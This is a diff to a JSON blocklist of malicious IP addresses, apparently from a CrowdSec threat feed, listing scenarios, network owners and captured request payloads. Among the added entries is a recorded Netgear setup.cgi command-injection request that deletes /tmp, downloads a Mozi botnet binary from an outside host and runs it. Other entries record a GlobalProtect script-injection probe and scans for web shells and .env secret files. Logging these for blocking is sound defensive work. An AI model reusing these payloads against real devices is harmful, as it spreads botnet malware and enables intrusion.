@@ -1,64 +1,13 @@
 {
-  "generated_at": "2026-12-25T13:00:00Z",
+  "generated_at": "2026-12-26T01:00:00Z",
   "ttl_days": 7,
   "scope": "crowdsec",
   "counts": {
-    "total": 55,
-    "v4": 55,
+    "total": 58,
+    "v4": 58,
     "v6": 0
   },
   "items": [
-    {
-      "ip": "167.99.64.114",
-      "family": "v4",
-      "first_seen": "2026-12-18T23:00:00Z",
-      "last_seen": "2026-12-18T23:00:00Z",
-      "scenarios": [
-        "crowdsec/http-admin-interface-probing",
-        "crowdsec/http-probing",
-        "crowdsec/http-wordpress-scan"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "167.99.64.0/20",
-      "payloads": [
-        "GET /moddofuns.php",
-        "GET /wp-content/filefuns.php",
-        "GET /wp-admin/filefuns.php",
-        "GET /wp-content/moddofuns.php",
-        "GET /wp-admin/moddofuns.php",
-        "GET /images/images/cache.php",
-        "GET /wp-admin/includes/includes/cache.php",
-        "GET /wp-admin/user/user/cache.php",
-        "GET /cleanup.php",
-        "GET /cache_flush.php",
-        "GET /healthcheck.php"
-      ]
-    },
-    {
-      "ip": "66.132.172.140",
-      "family": "v4",
-      "first_seen": "2026-12-18T13:00:00Z",
-      "last_seen": "2026-12-18T13:00:00Z",
-      "scenarios": [
-        "crowdsec/http-bad-user-agent",
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "398324",
-      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
-      "asn_prefix": "66.132.172.0/24",
-      "payloads": [
-        "GET /info.php",
-        "GET /",
-        "GET /debug/pprof/"
-      ]
-    },
     {
       "ip": "146.190.27.213",
       "family": "v4",
@@ -1391,6 +1340,117 @@
         "GET /.env.dev",
         "GET /.env.prod",
         "GET /.env.local"
+      ]
+    },
+    {
+      "ip": "159.203.113.79",
+      "family": "v4",
+      "first_seen": "2026-12-26T00:00:00Z",
+      "last_seen": "2026-12-26T00:00:00Z",
+      "scenarios": [
+        "crowdsec/http-dos-swithcing-ua",
+        "crowdsec/http-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "159.203.112.0/20",
+      "payloads": [
+        "HEAD /site1/",
+        "HEAD /blog/",
+        "HEAD /portal/",
+        "HEAD /media/",
+        "HEAD /v2/",
+        "HEAD /wordpress/",
+        "HEAD /cms/",
+        "HEAD /news/",
+        "HEAD /",
+        "HEAD /site/",
+        "HEAD /us/",
+        "HEAD /store/"
+      ]
+    },
+    {
+      "ip": "20.14.88.130",
+      "family": "v4",
+      "first_seen": "2026-12-25T19:00:00Z",
+      "last_seen": "2026-12-25T19:00:00Z",
+      "scenarios": [
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.0.0.0/11",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /owa/auth/logon.aspx"
+      ]
+    },
+    {
+      "ip": "203.101.186.151",
+      "family": "v4",
+      "first_seen": "2026-12-25T19:00:00Z",
+      "last_seen": "2026-12-25T19:00:00Z",
+      "scenarios": [
+        "crowdsec/http-cve-probing",
+        "crowdsec/netgear_rce",
+        "suricata/SERVER-WEBAPP Netgear DGN1000 series routers authentication bypass attempt"
+      ],
+      "sources": [
+        "crowdsec",
+        "suricata"
+      ],
+      "asn": "9541",
+      "asn_name": "CYBERNET-AP - Cyber Internet Services (Pvt) Ltd.",
+      "asn_prefix": "203.101.186.0/24",
+      "payloads": [
+        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*&wget+http://203.101.186.151:35868/Mozi.m+-O+/tmp/netgear&sh+netgear&curpath=/&currentsetting.htm=1",
+        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://203.101.186.151:35868/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1"
+      ]
+    },
+    {
+      "ip": "82.230.204.228",
+      "family": "v4",
+      "first_seen": "2026-12-25T18:00:00Z",
+      "last_seen": "2026-12-25T18:00:00Z",
+      "scenarios": [
+        "crowdsec/Enabling body inspection"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "12322",
+      "asn_name": "PROXAD Free SAS",
+      "asn_prefix": "82.230.192.0/19"
+    },
+    {
+      "ip": "217.69.10.232",
+      "family": "v4",
+      "first_seen": "2026-12-25T16:00:00Z",
+      "last_seen": "2026-12-25T17:00:00Z",
+      "scenarios": [
+        "crowdsec/CVE-2024-0012",
+        "crowdsec/http-cve-probing",
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "20473",
+      "asn_name": "AS-VULTR - The Constant Company, LLC",
+      "asn_prefix": "217.69.0.0/20",
+      "payloads": [
+        "GET /global-protect/portal/images/3NyON2lLzmYETYaa4646HPFprzZ.txt",
+        "GET /global-protect/login.esp",
+        "GET /php/ztp_gate.php/.js.map",
+        "GET /global-protect/login.esp?user=j%22&-alert(1)-%22x"
       ]
     }
   ]
